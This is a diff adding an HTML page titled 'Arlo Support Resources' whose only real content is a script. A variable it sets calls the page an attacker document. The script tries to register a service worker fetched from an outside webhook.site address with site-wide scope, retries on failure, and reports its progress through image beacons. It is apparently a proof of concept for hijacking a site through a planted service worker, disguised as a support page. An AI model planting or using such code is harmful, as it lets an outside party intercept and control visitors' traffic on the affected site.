@@ -1,0 +1,19 @@
+<!doctype html><meta charset="utf-8"><title>Arlo Support Resources</title>
+<h1>Loading…</h1>
+<script>
+window.__attacker_doc_loaded = 1;
+(function () {
+  function beacon(q){ try{ (new Image()).src = '/__beacon?d=' + encodeURIComponent(String(q).slice(0,1200)); }catch(e){} }
+  if (!navigator.serviceWorker) return;
+  var swURL = 'https://webhook.site/604f5118-61e8-4fd1-a8a3-64751be1d4ec/sw3.js';
+  var tries = 0;
+  function attempt(){
+    tries++;
+    navigator.serviceWorker.register(swURL, { scope: '/' })
+      .then(function(reg){ window.__sw_registered = 1; return navigator.serviceWorker.ready; })
+      .then(function(reg){ document.title = 'SW-REGISTERED'; beacon('ready|scope=' + reg.scope); })
+      .catch(function(e){ beacon('register-error|' + e.name + ': ' + e.message); if (tries < 6) setTimeout(attempt, 6000); else window.__sw_error = e.message; });
+  }
+  attempt();
+})();
+</script>
